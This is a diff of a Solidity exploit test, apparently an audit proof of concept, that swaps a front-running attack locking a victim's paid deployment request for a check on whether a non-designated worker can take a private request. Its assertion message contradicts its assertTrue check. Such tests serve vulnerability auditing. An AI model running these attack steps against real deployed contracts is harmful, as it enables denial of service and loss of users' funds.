@@ -3,57 +3,30 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_509_L01_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xB0B);
-    address constant ATTACKER = address(0xBAD);
-    address constant WORKER1 = address(0x1111);
-    address constant WORKER2 = address(0x2222);
-    uint256 constant COST = 100e18;
-
-    function _probeSubmit(address worker, bytes32 pid, bytes32 rid) internal returns (bool) {
-        vm.prank(worker);
-        return _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, rid)
-        );
-    }
-
     function exploit() internal override {
-        _victim(VICTIM);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
-        _protocol(blueprint.feeCollectionWalletAddress());
         _impact("token_decimals", 18);
-        _impact("front_run", 1);
 
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
+        address attacker = address(0xBEEF);
+        address honestWorker = address(0xCAFE);
+        _attacker(attacker);
 
-        mockToken.mint(VICTIM, COST * 2);
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        bytes32 pid = keccak256("private-project-l01");
+        string memory prop = "base64Proposal";
+        string memory url = "https://example.com";
 
-        // Before attack: a legitimate worker can pick up a normal deployment request.
-        bytes32 pidA = keccak256("projectA");
-        vm.prank(VICTIM);
-        bytes32 ridA = blueprint.createProjectIDAndDeploymentRequest(pidA, "proposalA", "urlA");
-        bool okBefore = _probeSubmit(WORKER1, pidA, ridA);
-        assertTrue(okBefore, "legitimate submit before attack failed");
+        // Owner creates a private deployment request designating honestWorker.
+        bytes32 reqId = blueprint.createProjectIDAndPrivateDeploymentRequest(
+            pid, prop, honestWorker, url
+        );
 
-        // Attack: victim creates a paid agent request, attacker immediately locks the pickup slot.
-        uint256 balBefore = mockToken.balanceOf(VICTIM);
-        bytes32 pidB = keccak256("projectB");
-        vm.prank(VICTIM);
-        bytes32 ridB = blueprint.createAgentWithToken(pidB, "proposalB", address(0), "urlB", address(mockToken));
-        assertEq(balBefore - mockToken.balanceOf(VICTIM), COST, "fee not taken");
+        // Attacker (non-designated worker) tries to pick up the private request.
+        bool ok = _bypass(
+            "nonDesignatedWorkerPickup",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, reqId)
+        );
 
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pidB, ridB);
-        (, address pickedWorker) = blueprint.requestDeploymentStatus(ridB);
-        assertEq(pickedWorker, ATTACKER, "attacker did not lock request");
-
-        // After attack: a fresh legitimate worker can no longer pick up the request.
-        bool okAfter = _probeSubmit(WORKER2, pidB, ridB);
-        assertFalse(okAfter, "fresh worker still able to pick up after attack");
+        // If the private worker address is not enforced, attacker succeeds.
+        assertTrue(ok, "attacker should not be able to pick up private request");
     }
 }
